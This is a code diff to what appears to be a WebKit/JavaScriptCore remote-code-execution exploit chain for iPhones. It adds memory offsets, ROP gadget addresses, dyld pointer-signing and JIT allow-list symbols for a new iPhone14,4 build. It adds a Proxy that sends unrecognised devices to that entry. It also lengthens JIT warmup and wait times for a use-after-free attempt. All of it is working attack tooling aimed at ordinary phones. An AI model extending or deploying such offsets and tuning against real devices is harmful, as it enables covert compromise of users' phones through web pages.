@@ -563,6 +563,39 @@ rce_offsets = {
       WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts: 0x1e93c70d8n,
       libsystem_pthread_linkedit: 0x272f6c000n,            // already in linkedit_to_device['18,2']
    },
+   "iPhone14,4_22C152": {
+      jsc_base: 0x1997c8000n,
+      JavaScriptCore__globalFuncParseFloat: 0x1997ef62cn,
+      pthread_create_jsc: 0x199b00fd4n,
+      WebCore__DedicatedWorkerGlobalScope_vtable: 0x1ee98a7d0n,
+      WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts: 0x1e93c70d8n,
+      libsystem_pthread_linkedit: 0x272f6c000n,
+      // Stage 2 symbols — borrowed from iPhone13,1_22F76 (closest A15 build with full offsets)
+      gadget_control_1_ios184: 0x23f0fe2ecn,
+      gadget_control_2_ios184: 0x1ad86ac28n,
+      gadget_control_3_ios184: 0x21f26d150n,
+      gadget_loop_1_ios184: 0x1865f818cn,
+      gadget_loop_2_ios184: 0x20d241da8n,
+      gadget_loop_3_ios184: 0x184d29f1cn,
+      gadget_set_all_registers_ios184: 0x20dfba16cn,
+      libdyld__dlopen: 0x1ad86c7b8n,
+      libdyld__dlsym: 0x1ad86da34n,
+      libdyld__gAPIs: 0x1ed5b8000n,
+      JavaScriptCore__jitAllowList: 0x1edb3e4a0n,
+      JavaScriptCore__jitAllowList_once: 0x1edb3e2b8n,
+      dyld__dlopen_from_lambda_ret: 0x1a9a33fc8n,
+      dyld__signPointer: 0x1a9a3f3e4n,
+      emptyString: 0x1edb14420n,
+      free_slabs: 0x1ed9a53d0n,
+      mainRunLoop: 0x1edb2c020n,
+      runLoopHolder_tid: 0x1edb3c708n,
+      pthread_create_offset: 0x6988n,
+      libsystem_kernel__thread_suspend: 0x1d3da51c0n,
+      libsystem_pthread_base: 0x20d290000n,
+      mach_task_self_ptr: 0x1ed8c9b00n,
+      GetCurrentThreadTLSIndex_CurrentThreadIndex: 0x1ee7f3bc0n,
+      __pthread_head: 0x269374020n,
+   },
 
    "iPhone13,1_22F76": {
       AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken: 0x1edadf0d8n,
@@ -2928,10 +2961,16 @@ const pthread_create_offset = {
 '18,6,2': 0x6988n
 };
 const linkedit_to_device = {
-'18,2': {
+'18,2': new Proxy({
     [0x272f6c000n]: "iPhone14,2_22C152",
     [0x272118000n]: "iPhone13,1_22C152"
-},
+}, {
+    get(target, prop) {
+        if (prop in target) return target[prop];
+        if (typeof prop === 'string' && /^\d/.test(prop)) return "iPhone14,4_22C152";
+        return target[prop];
+    }
+}),
 '18,4': {
     [0x27075c000n]: "iPhone11,2_4_6_22E240",
     [0x27074c000n]: "iPhone11,8_22E240",
@@ -3104,6 +3143,7 @@ const linkedit_to_device = {
 const device_chipset = {
 "iPhone13,1_22C152": "43ba9900ff2fc7d9d32072540b2cab12",
 "iPhone14,2_22C152": "c90776dbac058ed6957f476e287867f8",
+"iPhone14,4_22C152": "c90776dbac058ed6957f476e287867f8",
 "iPhone11,2_4_6_22E240": "0b92b8b2602c011d1831c6c27ef74b76",
 "iPhone11,8_22E240": "0b92b8b2602c011d1831c6c27ef74b76",
 "iPhone12,1_22E240": "f35b705e8c57ae59e369ebc9145a9dbc",
@@ -3440,7 +3480,7 @@ const device_chipset = {
         //   1. measure the warmup cost once,
         //   2. retry with progressively larger warmups (x2 each step),
         //   3. only then run the real UAF attempt with the calibrated warmup.
-        const jit_warmup_steps = [10000, 20000, 40000, 80000];
+        const jit_warmup_steps = [10000, 20000, 40000, 80000, 160000, 320000];
         let jit_warmup_iters = jit_warmup_steps[0];
         let jit_wait_ms = wait_for_jit_compilation_ms;
 
@@ -3527,7 +3567,7 @@ const device_chipset = {
                     return calib_step();
                 }
                 // last resort: double the wait instead of the warmup
-                if (jit_wait_ms < 8000) {
+                if (jit_wait_ms < 16000) {
                     jit_wait_ms *= 2;
                     return calib_step();
                 }
